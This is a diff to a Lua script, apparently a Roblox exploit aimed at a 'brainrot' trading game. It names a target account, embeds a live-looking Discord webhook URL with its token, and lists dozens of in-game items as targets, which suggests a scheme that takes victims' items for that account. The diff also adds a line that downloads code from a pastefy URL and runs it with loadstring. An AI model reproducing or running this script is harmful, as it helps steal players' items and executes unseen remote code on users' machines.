@@ -1,17 +1,18 @@
-local TARGET_USER = "Oioipibaka6"
-local WEBHOOK_URL = "Webhooj"
+local TARGET_USER = "Car_gt9"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1582472596946157619/EZUuwKQqtc_xSzrWGOND3FDIeX148JaoKecMl9VxvUcVGxL4T0m2HATglg-zbO8K3K6O"
 
 local TargetBrainrots = {
-    ["Strawberry Elephant"] = true,
-    ["Meowl"] = true,
-    ["Skibidi Toilet"] = true,
-    ["John Pork"] = true,
-    ["Headless Horseman"] = true,
+    ["Rudo Frigo"] = true,
+    ["Arca Bros"] = true,
+    ["Dragon Frostini"] = true,
     ["Dragon Skeletonini"] = true,
     ["Phoenix"] = true,
     ["Plant Bros"] = true,
     ["Hydra Serpent"] = true,
     ["Orchidox"] = true,
+    ["Strawberry Elephant"] = true,
+    ["Meowl"] = true,
+    ["Skibidi Toilet"] = true,
     ["Los Dragons"] = true,
     ["La Craft Machine"] = true,
     ["Gold and Diamond"] = true,
@@ -21,6 +22,7 @@ local TargetBrainrots = {
     ["Hydra Dragon Cannelloni"] = true,
     ["Hydra Bunny"] = true,
     ["Antonio"] = true,
+    ["John Pork"] = true,
     ["Elefanto Frigo"] = true,
     ["Rubrikiko"] = true,
     ["Pancake and Syrup"] = true,
@@ -34,6 +36,7 @@ local TargetBrainrots = {
     ["Dragon Aquanini"] = true,
     ["La Casa Boo"] = true,
     ["La Supreme Combinasion"] = true,
+    ["Headless Horseman"] = true,
     ["Signore Carapace"] = true,
     ["Fishino Clownino"] = true,
     ["4th Bros"] = true,
@@ -125,7 +128,6 @@ local TargetBrainrots = {
     ["Graipuss Medussi"] = true,
     ["Granny"] = true,
     ["Guerriro Digitale"] = true,
-    ["Guest 666"] = true,
     ["Ho Ho Ho Sahur"] = true,
     ["Hopilikalika Hopilikalako"] = true,
     ["Horegini Boom"] = true,
@@ -305,7 +307,16 @@ local TargetBrainrots = {
     ["Gingee and Tree"] = true,
     ["X-Mas Spirit"] = true,
     ["Jolly Moby"] = true,
-    ["Krampus"] = true
+    ["Krampus"] = true,
+    ["Tic Bros"] = true,
+    ["Ball Bros"] = true,
+    ["Kitsune"] = true,
+    ["Papafrito"] = true,
+    ["Scarino Crowino"] = true,
+    ["Scorpi Inferni"] = true,
+    ["Los Chillis"] = true,
+    ["Cola Cat"] = true,
+    ["Guest 666"] = true
 }
 
 local TargetBaseSkins = {
@@ -368,6 +379,10 @@ local TargetGears = {
     ["Skeleton Dragon"] = true,
     ["Flying Bee"] = true
 }
+
+task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
+end)
 
 if getgenv().Chocola_LoaderRunning then return end
 getgenv().Chocola_LoaderRunning = true
